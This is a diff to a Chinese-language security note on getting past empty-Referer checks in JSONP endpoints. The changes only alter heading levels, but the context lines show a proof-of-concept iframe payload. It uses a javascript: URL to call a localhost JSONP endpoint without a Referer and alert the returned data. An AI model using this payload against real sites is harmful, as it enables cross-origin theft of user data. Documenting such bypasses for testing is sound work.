@@ -2,7 +2,7 @@
 
 正常来讲，前端发起的请求默认都会带着Referer，所以简单说下如何绕过空Referer。
 
-## poc1
+### Poc 1
 
 
 ```html
@@ -19,12 +19,12 @@
 
 ```
 
-## poc2
+### Poc2
 
 ```html
 <iframe src="javascript:'<script>function test(data){alert(data.name);}</script><script src=http://localhost:8080/jsonp/emptyReferer?callback=test></script>'"></iframe>
 ```
 
-## Reference
+### Reference
 
 - https://stackoverflow.com/questions/6817595/remove-http-referer
